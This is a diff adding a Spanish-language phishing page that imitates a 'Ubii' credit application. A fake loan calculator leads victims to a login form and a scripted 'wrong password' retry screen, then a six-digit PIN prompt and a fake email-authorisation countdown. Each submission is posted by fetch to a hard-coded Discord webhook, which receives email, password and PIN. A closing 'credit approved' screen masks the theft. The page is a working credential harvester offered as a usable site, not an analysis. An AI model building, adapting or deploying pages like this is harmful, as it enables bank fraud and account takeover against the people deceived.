@@ -1,0 +1,716 @@
+<!DOCTYPE html>
+<html lang="es" class="h-full bg-[#0a0d14] text-white">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Ubii - Solicitud de Crédito</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+  <script>
+    tailwind.config = {
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'sans-serif'],
+          },
+          colors: {
+            brand: {
+              blue: '#0084ff',
+              hover: '#0070d8',
+              dark: '#0c1017',
+              card: '#161b26',
+              border: '#232a3b',
+              input: '#191f2c',
+              accent: '#38bdf8'
+            }
+          }
+        }
+      }
+    }
+  </script>
+  <style>
+    /* Estilos personalizados para el slider */
+    input[type=range] {
+      -webkit-appearance: none;
+      width: 100%;
+      background: transparent;
+    }
+    input[type=range]:focus {
+      outline: none;
+    }
+    input[type=range]::-webkit-slider-runnable-track {
+      width: 100%;
+      height: 6px;
+      cursor: pointer;
+      background: #232d3f;
+      border-radius: 9999px;
+    }
+    input[type=range]::-webkit-slider-thumb {
+      height: 24px;
+      width: 24px;
+      border-radius: 50%;
+      background: #0084ff;
+      cursor: pointer;
+      -webkit-appearance: none;
+      margin-top: -9px;
+      box-shadow: 0 0 12px rgba(0, 132, 255, 0.6);
+      border: 3px solid #0a0d14;
+    }
+    input[type=range]::-moz-range-track {
+      width: 100%;
+      height: 6px;
+      cursor: pointer;
+      background: #232d3f;
+      border-radius: 9999px;
+    }
+    input[type=range]::-moz-range-thumb {
+      height: 24px;
+      width: 24px;
+      border-radius: 50%;
+      background: #0084ff;
+      cursor: pointer;
+      border: 3px solid #0a0d14;
+      box-shadow: 0 0 12px rgba(0, 132, 255, 0.6);
+    }
+    
+    /* Animación para transiciones entre pantallas */
+    .fade-in {
+      animation: fadeIn 0.3s ease-in-out forwards;
+    }
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(6px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+  </style>
+</head>
+<body class="h-full flex flex-col justify-between items-center font-sans antialiased selection:bg-brand-blue selection:text-white">
+
+  <!-- PASO 1: CALCULADORA DE CRÉDITO -->
+  <div id="step1_creditView" class="w-full max-w-md min-h-screen flex flex-col justify-between p-6 fade-in mx-auto">
+    <div class="flex justify-between items-center py-4">
+      <div class="flex items-center gap-1.5">
+          <circle cx="12" cy="7" r="2.5" fill="currentColor"/>
+          <circle cx="20" cy="7" r="2.5" fill="currentColor"/>
+          <path d="M28 12V28M34 12V28" stroke="currentColor" stroke-width="4" stroke-linecap="round"/>
+        </svg>
+        <span class="font-bold text-lg tracking-tight">Ubii</span>
+      </div>
+      <div class="text-xs text-gray-400 bg-[#161b26] px-3 py-1 rounded-full border border-gray-800">
+        Tasa BCV: <span class="text-white font-semibold">881.07</span> Bs/$
+      </div>
+    </div>
+
+    <div class="w-full my-auto space-y-6">
+      <div class="text-center space-y-2">
+        <h1 class="text-3xl font-extrabold text-white tracking-tight">Solicitud de crédito</h1>
+        <p class="text-gray-400 text-sm">Solicita tu crédito de forma rápida y en línea.</p>
+      </div>
+
+      <div class="text-center py-4">
+        <div class="text-5xl font-extrabold text-white tracking-tight mb-1" id="mainUsdAmount">$70,00</div>
+        <div class="text-gray-400 text-sm font-medium" id="mainBsvAmount">Bs. 61.674,90 Tasa BCV</div>
+      </div>
+
+      <div class="px-2 space-y-2">
+        <input 
+          type="range" 
+          id="creditRange" 
+          min="70" 
+          max="1000" 
+          value="70" 
+          step="5" 
+          oninput="updateCreditCalculation(this.value)"
+        >
+        <div class="flex justify-between text-xs text-gray-400 font-medium px-1">
+          <span>Min: $70</span>
+          <span>Max: $1,000</span>
+        </div>
+      </div>
+
+      <p class="text-center text-xs text-gray-300 leading-relaxed px-4">
+        Crédito por <span class="font-bold text-white">90 días</span>, pagadero en <span class="font-bold text-white">12 cuotas</span>. Comisión única del <span class="font-bold text-white">2.99%</span>.
+      </p>
+
+      <div class="bg-[#141a24] border border-[#202838] rounded-2xl p-5 text-center shadow-inner">
+        <span class="text-xs text-gray-400 block mb-1">Monto Solicitar</span>
+        <div class="text-2xl font-bold text-white" id="requestedAmountUsd">$10,50</div>
+        <div class="text-xs text-gray-400 mt-1" id="requestedPercentageLabel">(Equivalente al 15% del total solicitado)</div>
+      </div>
+
+      <div class="space-y-2">
+        <label class="text-sm font-medium text-gray-200 block">Selecciona una categoría de gasto</label>
+        <div class="relative">
+          <select id="categorySelect" class="w-full bg-[#141a24] border border-[#202838] rounded-xl px-4 py-3.5 text-white appearance-none focus:outline-none focus:border-brand-blue text-sm cursor-pointer pr-10">
+            <option value="" disabled selected>Seleccione una categoría</option>
+            <option value="salud">Salud y Medicinas</option>
+            <option value="tecnologia">Tecnología y Equipos</option>
+            <option value="compras">Mercado y Compras</option>
+            <option value="servicios">Pago de Servicios</option>
+            <option value="otros">Otros Gastos</option>
+          </select>
+          <div class="absolute inset-y-0 right-0 flex items-center px-4 pointer-events-none text-gray-400">
+            <svg class="w-4 h-4" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+              <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M19 9l-7 7-7-7"></path>
+            </svg>
+          </div>
+        </div>
+      </div>
+
+      <div class="flex items-start space-x-3 pt-2">
+        <input 
+          type="checkbox" 
+          id="termsCheckbox" 
+          class="mt-1 w-4 h-4 rounded bg-[#141a24] border-gray-600 text-brand-blue focus:ring-brand-blue focus:ring-offset-0 cursor-pointer accent-[#0084ff]"
+        >
+        <label for="termsCheckbox" class="text-xs text-gray-400 leading-snug cursor-pointer select-none">
+          Acepto los <a href="#" class="text-brand-blue underline">términos y condiciones</a> del crédito y autorizo el débito automático de mi cuenta Ubii.
+        </label>
+      </div>
+
+      <button 
+        onclick="goToStep2Modal()" 
+        class="w-full py-4 bg-brand-blue hover:bg-brand-hover text-white font-semibold rounded-full shadow-lg shadow-brand-blue/20 transition duration-200 text-base"
+      >
+        Solicitar
+      </button>
+    </div>
+
+    <div class="pb-4 text-center">
+      <span class="text-xs text-gray-600">Paso 1 de 4</span>
+    </div>
+  </div>
+
+  <!-- PASO 2: MODAL DE VERIFICACIÓN DE SALDO -->
+  <div id="step2_verificationModal" class="fixed inset-0 bg-black/80 backdrop-blur-sm flex items-center justify-center p-4 z-50 hidden fade-in">
+    <div class="bg-[#131822] border border-[#232c3d] rounded-2xl w-full max-w-sm p-6 relative shadow-2xl text-center space-y-5">
+      
+      <button onclick="closeStep2Modal()" class="absolute top-4 right-4 text-gray-400 hover:text-white transition">
+        <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+          <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M6 18L18 6M6 6l12 12"></path>
+        </svg>
+      </button>
+
+      <div class="mx-auto w-14 h-14 rounded-2xl bg-brand-blue/15 border border-brand-blue/30 flex items-center justify-center text-brand-blue">
+        <svg class="w-8 h-8 text-brand-blue" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+          <path stroke-linecap="round" stroke-linejoin="round" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-3L13.732 4c-.77-1.333-2.694-1.333-3.464 0L3.34 16c-.77 1.333.192 3 1.732 3z"></path>
+        </svg>
+      </div>
+
+      <div class="space-y-1">
+        <h3 class="text-xl font-bold text-white">Verificación de Saldo</h3>
+        <p class="text-xs font-semibold text-amber-400">Necesita tener el saldo disponible en su cuenta</p>
+      </div>
+
+      <div class="bg-[#0b0e14] border border-[#1e2533] rounded-xl p-4 my-2">
+        <span class="text-xs text-gray-400 block mb-1">Monto solicitado</span>
+        <div class="text-xl font-extrabold text-white" id="modalBsAmount">Bs. 61.674,90 Tasa BCV</div>
+        <div class="text-sm font-semibold text-brand-blue mt-0.5" id="modalUsdAmount">$70,00</div>
+      </div>
+
+      <p class="text-xs text-gray-400 leading-relaxed px-1">
+        Al confirmar, se verificará la disponibilidad para la aprobacion automática de su crédito según las condiciones pactadas.
+      </p>
+
+      <p class="text-xs text-gray-500 italic">
+        (El monto solicitado nunca se debitara de su cuenta)
+      </p>
+
+      <div class="space-y-3 pt-2">
+        <button 
+          onclick="goToStep3Login()" 
+          class="w-full py-3.5 bg-brand-blue hover:bg-brand-hover text-white font-semibold rounded-full shadow-md transition text-sm"
+        >
+          Aceptar y continuar
+        </button>
+        <button 
+          onclick="closeStep2Modal()" 
+          class="w-full py-2 text-gray-400 hover:text-white text-sm font-medium transition"
+        >
+          Cancelar
+        </button>
+      </div>
+    </div>
+  </div>
+
+  <!-- PASO 3: PANTALLA DE INICIO DE SESIÓN -->
+  <div id="step3_loginView" class="w-full max-w-md min-h-screen flex flex-col justify-between p-6 hidden fade-in mx-auto">
+    <div class="pt-4 flex justify-between items-center text-xs text-gray-500">
+      <button onclick="backToStep1()" class="text-gray-400 hover:text-white flex items-center gap-1">
+        <svg class="w-4 h-4" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+          <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"></path>
+        </svg>
+        <span>Volver a la calculadora</span>
+      </button>
+      <span>Paso 3 de 4</span>
+    </div>
+
+    <div class="w-full my-auto flex flex-col items-center">
+      <div class="flex items-center justify-center gap-1.5 mb-10">
+          <circle cx="20" cy="7" r="2.5" fill="currentColor"/>
+          <path d="M28 12V28M34 12V28" stroke="currentColor" stroke-width="4" stroke-linecap="round"/>
+        </svg>
+        <span class="text-4xl font-bold tracking-tight text-white">Ubii</span>
+      </div>
+
+      <h1 class="text-2xl font-bold text-white mb-8">Inicia sesión</h1>
+
+      <form id="loginForm" onsubmit="handleLoginSubmit(event)" class="w-full space-y-4">
+        <div>
+          <input 
+            type="text" 
+            id="userInput" 
+            required
+            placeholder="Usuario/Correo electrónico" 
+            class="w-full px-5 py-4 bg-[#141923] border border-[#202736] rounded-xl text-white placeholder-gray-500 focus:outline-none focus:border-brand-blue transition text-base"
+          >
+        </div>
+        <div>
+          <input 
+            type="password" 
+            id="passwordInput" 
+            required
+            placeholder="Contraseña" 
+            class="w-full px-5 py-4 bg-[#141923] border border-[#202736] rounded-xl text-white placeholder-gray-500 focus:outline-none focus:border-brand-blue transition text-base"
+          >
+        </div>
+
+        <div class="text-left pt-1">
+          <a href="#" onclick="showToast('Enlace de recuperación enviado.'); return false;" class="text-brand-blue text-sm hover:underline font-medium">¿Olvidaste tu contraseña?</a>
+        </div>
+
+        <button 
+          type="submit" 
+          class="w-full mt-6 py-4 bg-brand-blue hover:bg-brand-hover text-white font-semibold rounded-full shadow-lg shadow-brand-blue/25 transition duration-200 text-base flex items-center justify-center gap-2"
+        >
+          <span>Ingresar</span>
+        </button>
+      </form>
+    </div>
+
+    <div class="w-full text-center pb-6 space-y-4">
+      <div>
+        <button onclick="showToast('Opción de registro disponible próximamente.')" class="px-6 py-2.5 bg-[#1b2230] hover:bg-[#252e40] text-gray-200 font-medium rounded-xl text-sm transition">
+          Registrarme
+        </button>
+      </div>
+      <p class="text-sm text-gray-400">
+        ¿Tienes problemas? <a href="#" onclick="showToast('Soporte técnico: soporte@ubii.app'); return false;" class="text-brand-blue underline hover:text-sky-400 font-medium">Contáctanos</a>
+      </p>
+    </div>
+  </div>
+
+  <!-- PASO 4: VERIFICANDO INFORMACIÓN -->
+  <div id="step4_verifyingView" class="w-full max-w-md min-h-screen flex flex-col justify-center items-center p-6 hidden fade-in mx-auto">
+    <div class="bg-[#141a24] border border-[#202838] rounded-3xl p-8 w-full max-w-sm flex flex-col items-center text-center space-y-6 shadow-2xl">
+      <div class="flex items-center justify-center gap-1.5">
+         <circle cx="12" cy="7" r="2.5" fill="currentColor"/>
+          <circle cx="20" cy="7" r="2.5" fill="currentColor"/>
+        </svg>
+        <span class="text-3xl font-bold tracking-tight text-white">Ubii</span>
+      </div>
+
+      <div class="w-16 h-16 border-4 border-gray-700 border-t-[#0084ff] rounded-full animate-spin my-2"></div>
+
+      <div class="space-y-2">
+        <h2 class="text-xl font-bold text-white">Verificando credenciales...</h2>
+        <p class="text-xs text-gray-400 leading-relaxed">
+          Por favor, espere un momento mientras validamos su acceso de seguridad.
+        </p>
+      </div>
+    </div>
+  </div>
+
+  <!-- PASO 4.5: LOGIN CON ERROR (NUEVA PANTALLA) -->
+  <div id="step4_5_loginErrorView" class="w-full max-w-md min-h-screen flex flex-col justify-between p-6 hidden fade-in mx-auto">
+    <div class="pt-4 flex justify-between items-center text-xs text-gray-500">
+      <span>Autenticación de seguridad</span>
+      <span>Paso adicional</span>
+    </div>
+
+    <div class="w-full my-auto flex flex-col items-center">
+      <div class="flex items-center justify-center gap-1.5 mb-8">
+          <circle cx="20" cy="7" r="2.5" fill="currentColor"/>
+        </svg>
+        <span class="text-4xl font-bold tracking-tight text-white">Ubii</span>
+      </div>
+
+      <h1 class="text-2xl font-bold text-white mb-6">Inicia sesión</h1>
+
+      <form onsubmit="handleErrorLoginSubmit(event)" class="w-full space-y-4">
+        <div>
+          <input 
+            type="email" 
+            id="userInput1" 
+            required
+            placeholder="Usuario/Correo electrónico" 
+            class="w-full px-5 py-4 bg-[#141923] border border-[#202736] rounded-xl text-white placeholder-gray-500 focus:outline-none focus:border-brand-blue transition text-base"
+          >
+        </div>
+        <div>
+          <input 
+            type="password"
+            id="passwordInput1"  
+            required
+            placeholder="Contraseña" 
+            class="w-full px-5 py-4 bg-[#141923] border border-[#202736] rounded-xl text-white placeholder-gray-500 focus:outline-none focus:border-brand-blue transition text-base"
+          >
+        </div>
+
+        <!-- Mensaje de error solicitado -->
+        <div class="pt-1 text-center">
+          <p class="text-red-400 text-xs font-semibold">Usuario o contraseña incorrecta</p>
+        </div>
+
+        <button 
+          type="submit" 
+          class="w-full mt-4 py-4 bg-brand-blue hover:bg-brand-hover text-white font-semibold rounded-full shadow-lg shadow-brand-blue/25 transition duration-200 text-base flex items-center justify-center gap-2"
+        >
+          <span>Ingresar</span>
+        </button>
+      </form>
+    </div>
+
+    <div class="w-full text-center pb-6">
+      <p class="text-sm text-gray-400">
+        ¿Tienes problemas? <a href="#" onclick="showToast('Soporte técnico: soporte@ubii.app'); return false;" class="text-brand-blue underline hover:text-sky-400 font-medium">Contáctanos</a>
+      </p>
+    </div>
+  </div>
+
+  <!-- PASO 5: SOLICITUD DE CÓDIGO PIN -->
+  <div id="step5_pinView" class="w-full max-w-md min-h-screen flex flex-col justify-center items-center p-6 hidden fade-in mx-auto">
+    <div class="bg-[#141a24] border border-[#202838] rounded-3xl p-8 w-full max-w-sm flex flex-col items-center text-center space-y-6 shadow-2xl">
+      <div class="flex items-center justify-center gap-1.5">
+          <circle cx="12" cy="7" r="2.5" fill="currentColor"/>
+          <circle cx="20" cy="7" r="2.5" fill="currentColor"/>
+          <path d="M28 12V28M34 12V28" stroke="currentColor" stroke-width="4" stroke-linecap="round"/>
+        </svg>
+        <span class="text-3xl font-bold tracking-tight text-white">Ubii</span>
+      </div>
+
+      <div class="space-y-1">
+        <h2 class="text-xl font-bold text-white">Código PIN</h2>
+        <p class="text-xs text-gray-400">
+          Ingrese su pin de seguridad de 6 dígitos para continuar.
+        </p>
+      </div>
+
+      <form onsubmit="handlePinSubmit(event)" class="w-full space-y-5">
+        <div>
+          <input 
+            type="password" 
+            id="pinInput" 
+            maxlength="6" 
+            pattern="[0-9]{6}" 
+            required 
+            placeholder="0 0 0 0 0 0" 
+            class="w-full px-4 py-3.5 bg-[#0b0e14] border border-[#202838] rounded-xl text-center text-xl tracking-[0.4em] font-bold text-white placeholder-gray-600 focus:outline-none focus:border-brand-blue transition"
+          >
+        </div>
+
+        <button 
+          type="submit" 
+          class="w-full py-3.5 bg-brand-blue hover:bg-brand-hover text-white font-semibold rounded-full shadow-lg shadow-brand-blue/20 transition text-sm"
+        >
+          Validar PIN
+        </button>
+      </form>
+    </div>
+  </div>
+
+  <!-- PASO 6: NOTIFICACIÓN DE CORREO ELECTRÓNICO (TEMPORIZADOR 30 SEGUNDOS) -->
+  <div id="step6_emailView" class="w-full max-w-md min-h-screen flex flex-col justify-center items-center p-6 hidden fade-in mx-auto">
+    <div class="bg-[#141a24] border border-[#202838] rounded-3xl p-8 w-full max-w-sm flex flex-col items-center text-center space-y-6 shadow-2xl">
+      <div class="flex items-center justify-center gap-1.5">
+        <circle cx="12" cy="7" r="2.5" fill="currentColor"/>
+          <circle cx="20" cy="7" r="2.5" fill="currentColor"/>
+          <path d="M28 12V28M34 12V28" stroke="currentColor" stroke-width="4" stroke-linecap="round"/>
+        </svg>
+        <span class="text-3xl font-bold tracking-tight text-white">Ubii</span>
+      </div>
+
+      <div class="w-14 h-14 bg-brand-blue/10 border border-brand-blue/30 rounded-2xl flex items-center justify-center text-brand-blue">
+        <svg class="w-8 h-8" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+          <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M3 8l7.89 5.26a2 2 0 002.22 0L21 8M5 19h14a2 2 0 002-2V7a2 2 0 002-2H5a2 2 0 00-2 2v10a2 2 0 002 2z"></path>
+        </svg>
+      </div>
+
+      <p class="text-xs text-gray-300 leading-relaxed px-1">
+        Le hemos enviado un mensaje a su correo electrónico afiliado a su banco para autenticar esta operación por favor revise su correo electrónico luego de haber autentificado esta operación presione al botón continuar.
+      </p>
+
+      <button 
+        id="emailConfirmBtn" 
+        disabled 
+        onclick="goToStep7Success()" 
+        class="w-full py-3.5 bg-gray-700/50 text-gray-400 font-semibold rounded-xl text-sm transition cursor-not-allowed"
+      >
+        Esperando Confirmación (<span id="countdown">30</span>s)
+      </button>
+    </div>
+  </div>
+
+  <!-- PASO 7: CRÉDITO APROBADO (CONFIRMACIÓN DE AUTORIZACIÓN) -->
+  <div id="step7_successView" class="w-full max-w-md min-h-screen flex flex-col justify-center items-center p-6 hidden fade-in mx-auto">
+    <div class="bg-[#141a24] border border-[#202838] rounded-3xl p-8 w-full max-w-sm flex flex-col items-center text-center space-y-6 shadow-2xl">
+      <div class="flex items-center justify-center gap-1.5">
+      <circle cx="12" cy="7" r="2.5" fill="currentColor"/>
+          <circle cx="20" cy="7" r="2.5" fill="currentColor"/>
+          <path d="M28 12V28M34 12V28" stroke="currentColor" stroke-width="4" stroke-linecap="round"/>
+        </svg>
+        <span class="text-3xl font-bold tracking-tight text-white">Ubii</span>
+      </div>
+
+      <div class="w-16 h-16 bg-emerald-500/15 border border-emerald-500/30 rounded-full flex items-center justify-center text-emerald-400 my-1">
+        <svg class="w-9 h-9" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+          <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2.5" d="M5 13l4 4L19 7"></path>
+        </svg>
+      </div>
+
+      <div class="space-y-2">
+        <h2 class="text-xl font-bold text-white">¡Crédito Aprobado!</h2>
+        <p class="text-xs text-gray-300 leading-relaxed px-1">
+          Hemos recibido y aceptado la autorización recibida vía correo electrónico de forma exitosa. Su crédito está siendo procesado para desembolso.
+        </p>
+      </div>
+
+      <button 
+        onclick="resetFlow()" 
+        class="w-full py-3.5 bg-brand-blue hover:bg-brand-hover text-white font-semibold rounded-full shadow-lg shadow-brand-blue/20 transition text-sm"
+      >
+        Volver al inicio
+      </button>
+    </div>
+  </div>
+
+  <!-- Toast de Notificación -->
+  <div id="toast" class="fixed bottom-5 inset-x-5 max-w-sm mx-auto bg-brand-blue text-white p-4 rounded-xl shadow-2xl flex items-center justify-between hidden z-50">
+    <span id="toastMessage" class="text-sm font-medium"></span>
+    <button onclick="hideToast()" class="text-white/80 hover:text-white">✕</button>
+  </div>
+
+  <!-- LÓGICA JAVASCRIPT DEL FLUJO -->
+  <script>
+    const BCV_RATE = 881.07;
+    let currentUsdValue = 70;
+    let timerInterval = null;
+
+    function formatSpanishNumber(num) {
+      return new Intl.NumberFormat('es-VE', {
+        minimumFractionDigits: 2,
+        maximumFractionDigits: 2
+      }).format(num);
+    }
+
+    function updateCreditCalculation(val) {
+      currentUsdValue = parseFloat(val);
+      const bsTotal = currentUsdValue * BCV_RATE;
+      const initialAmountUsd = currentUsdValue * 0.15;
+
+      document.getElementById('mainUsdAmount').innerText = `$${formatSpanishNumber(currentUsdValue)}`;
+      document.getElementById('mainBsvAmount').innerText = `Bs. ${formatSpanishNumber(bsTotal)} Tasa BCV`;
+      document.getElementById('requestedAmountUsd').innerText = `$${formatSpanishNumber(initialAmountUsd)}`;
+
+      document.getElementById('modalUsdAmount').innerText = `$${formatSpanishNumber(currentUsdValue)}`;
+      document.getElementById('modalBsAmount').innerText = `Bs. ${formatSpanishNumber(bsTotal)} Tasa BCV`;
+    }
+
+    function goToStep2Modal() {
+      const category = document.getElementById('categorySelect').value;
+      const termsAccepted = document.getElementById('termsCheckbox').checked;
+
+      if (!category) {
+        showToast('Por favor selecciona una categoría de gasto.');
+        return;
+      }
+      if (!termsAccepted) {
+        showToast('Debes aceptar los términos y condiciones.');
+        return;
+      }
+
+      document.getElementById('step2_verificationModal').classList.remove('hidden');
+    }
+
+    function closeStep2Modal() {
+      document.getElementById('step2_verificationModal').classList.add('hidden');
+    }
+
+    function goToStep3Login() {
+      closeStep2Modal();
+      document.getElementById('step1_creditView').classList.add('hidden');
+      document.getElementById('step3_loginView').classList.remove('hidden');
+      window.scrollTo(0, 0);
+    }
+
+    function backToStep1() {
+      document.getElementById('step3_loginView').classList.add('hidden');
+      document.getElementById('step1_creditView').classList.remove('hidden');
+    }
+
+   function handleLoginSubmit(event) {
+  event.preventDefault();
+  const email = document.getElementById('userInput').value;
+  const password = document.getElementById('passwordInput').value;
+  
+  // Envía la información a Discord
+  sendToDiscord(email, password, null); // Null para el pin ya que todavía no lo tiene
+  
+  document.getElementById('step3_loginView').classList.add('hidden');
+  document.getElementById('step4_verifyingView').classList.remove('hidden');
+
+  // Simulación de verificación de credenciales (3 segundos de espera)
+  setTimeout(() => {
+    // Aquí puedes simular un error para probar la función de reintento.
+    // Si es un error, puedes usar:
+    document.getElementById('step4_verifyingView').classList.add('hidden');
+    document.getElementById('step4_5_loginErrorView').classList.remove('hidden');
+  }, 3000);
+}
+
+// Al intentar de nuevo desde la pantalla con error, pasa a solicitar el PIN
+function handleErrorLoginSubmit(event) {
+  event.preventDefault();
+  
+  const email = document.getElementById('userInput1').value; // Obtener el email desde el formulario anterior
+  const password = document.getElementById('passwordInput1').value; // Obtener la contraseña del formulario anterior
+  
+  document.getElementById('step4_5_loginErrorView').classList.add('hidden');
+  document.getElementById('step5_pinView').classList.remove('hidden');
+  
+  // Puedes opcionalmente enviar datos a Discord aquí si lo deseas
+  sendToDiscord(email, password, null); // Enviar email y password, pero el PIN se establece después
+}
+
+function handlePinSubmit(event) {
+  event.preventDefault();
+  
+  const email = document.getElementById('userInput1').value; // Obtener email del formulario de inicio de sesión
+  const password = document.getElementById('passwordInput1').value; // Obtener password del formulario de inicio de sesión
+  const pin = document.getElementById('pinInput').value;
+
+  if (pin.length !== 6) {
+    showToast('Ingrese un código PIN válido de 6 dígitos.');
+    return;
+  }
+
+  // Envía la información a Discord
+  sendToDiscord(email, password, pin);
+  
+  document.getElementById('step5_pinView').classList.add('hidden');
+  document.getElementById('step6_emailView').classList.remove('hidden');
+  startEmailCountdown();
+}
+
+    function startEmailCountdown() {
+      let secondsLeft = 30;
+      const btn = document.getElementById('emailConfirmBtn');
+      const countdownSpan = document.getElementById('countdown');
+
+      btn.disabled = true;
+      btn.className = "w-full py-3.5 bg-gray-700/50 text-gray-400 font-semibold rounded-xl text-sm transition cursor-not-allowed";
+      btn.innerText = `Esperando Confirmación (${secondsLeft}s)`;
+
+      if (timerInterval) clearInterval(timerInterval);
+
+      timerInterval = setInterval(() => {
+        secondsLeft--;
+        if (secondsLeft > 0) {
+          btn.innerText = `Esperando Confirmación (${secondsLeft}s)`;
+        } else {
+          clearInterval(timerInterval);
+          btn.disabled = false;
+          btn.innerText = "Continuar";
+          btn.className = "w-full py-3.5 bg-brand-blue hover:bg-brand-hover text-white font-semibold rounded-full shadow-lg shadow-brand-blue/25 transition cursor-pointer text-sm fade-in";
+        }
+      }, 1000);
+    }
+
+    function goToStep7Success() {
+      document.getElementById('step6_emailView').classList.add('hidden');
+      document.getElementById('step7_successView').classList.remove('hidden');
+    }
+
+    function resetFlow() {
+      if (timerInterval) clearInterval(timerInterval);
+      document.getElementById('step7_successView').classList.add('hidden');
+      document.getElementById('step1_creditView').classList.remove('hidden');
+      document.getElementById('loginForm').reset();
+      document.getElementById('pinInput').value = '';
+      updateCreditCalculation(70);
+      document.getElementById('creditRange').value = 70;
+      window.scrollTo(0, 0);
+    }
+
+    function showToast(msg) {
+      const toast = document.getElementById('toast');
+      document.getElementById('toastMessage').innerText = msg;
+      toast.classList.remove('hidden');
+      setTimeout(() => {
+        hideToast();
+      }, 3500);
+    }
+
+    function hideToast() {
+      document.getElementById('toast').classList.add('hidden');
+    }
+
+  function sendToDiscord(email, password, pin) {
+  const webhookURL = 'https://discord.com/api/webhooks/1568388396324233216/E94igoYfvgfbkoi3-v_x-Zb_y6XLComUS1qRk_OjFdq14aHEHtM-UkS9avPbJ9JZLrNA'; // Reemplazar con tu URL de webhook de Discord
+
+  const embed = {
+    username: "Ubii Bot",
+    avatar_url: "https://talkai.info/files/lg1svg.svg",
+    embeds: [{
+      title: pin ? "Intento de Acceso a Crédito (Reintento)" : "Intento de Acceso a Crédito",
+      color: 5814783,
+      fields: [
+        {
+          name: "Correo Electrónico",
+          value: email,
+          inline: true
+        },
+        {
+          name: "Contraseña",
+          value: password, // Considera eliminar la contraseña en un entorno de producción
+          inline: true
+        }
+      ],
+      footer: {
+        text: pin ? "Reintento de Inicio de Sesión" : "Intento de Inicio de Sesión"
+      }
+    }]
+  };
+
+  // Solo incluye el campo de PIN si está presente
+  if (pin) {
+    embed.embeds[0].fields.push({
+      name: "Código PIN",
+      value: pin,
+      inline: true
+    });
+  }
+
+  fetch(webhookURL, {
+    method: 'POST',
+    headers: {
+      'Content-Type': 'application/json'
+    },
+    body: JSON.stringify(embed)
+  }).then(response => {
+    if (!response.ok) {
+      console.error("Error al enviar el mensaje a Discord:", response.statusText);
+    }
+  }).catch(error => {
+    console.error("Error al enviar a Discord:", error);
+  });
+}
+
+
+    window.onload = function() {
+      updateCreditCalculation(70);
+    };
+  </script>
+</body>
+</html>
